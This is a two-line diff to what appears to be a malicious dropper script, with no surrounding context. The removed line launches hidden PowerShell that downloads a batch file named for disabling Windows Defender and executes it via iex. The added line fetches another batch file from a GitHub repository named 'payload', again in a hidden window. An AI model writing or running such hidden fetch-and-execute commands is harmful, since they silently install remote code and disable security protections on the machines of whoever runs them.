@@ -1,2 +1,2 @@
 
-powershell -WindowStyle Hidden "irm raw.githubusercontent.com/ninhpn1337/Disable-Windows-Defender/refs/heads/main/source.bat | iex"
+powershell -WindowStyle Hidden "irm github.com/hohoname/payload/releases/download/11/Al.Baghdadi.2.bat"
